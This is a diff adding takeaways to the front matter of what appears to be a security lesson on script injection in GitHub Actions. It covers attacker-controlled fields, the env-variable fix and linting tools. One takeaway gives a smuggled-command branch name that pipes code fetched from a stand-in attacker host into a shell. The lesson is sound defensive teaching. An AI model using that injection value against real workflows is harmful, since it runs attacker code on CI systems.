@@ -4,6 +4,12 @@ order: 6
 level: pipeline-threats
 summary: "How a pull request title, a branch name or a commit message becomes shell code inside a run step, which fields an attacker controls, and the environment-variable fix."
 topics: ["script injection", "untrusted input", "GitHub Actions"]
+takeaways:
+  - "A workflow expression is pasted into the script text before the shell runs, so attacker text becomes code."
+  - "Fix: pass the value through `env:` and use it quoted, as data rather than syntax."
+  - "Attacker-controlled fields include PR title and body, `github.head_ref`, issue and comment bodies and commit messages."
+  - "A branch name is the sneaky input; `a;curl${IFS}evil.example|sh` is a valid name."
+  - "Run `actionlint` or `zizmor` on workflow changes so the next risky `run:` line is caught."
 ---
 
 ## Text that turns into code
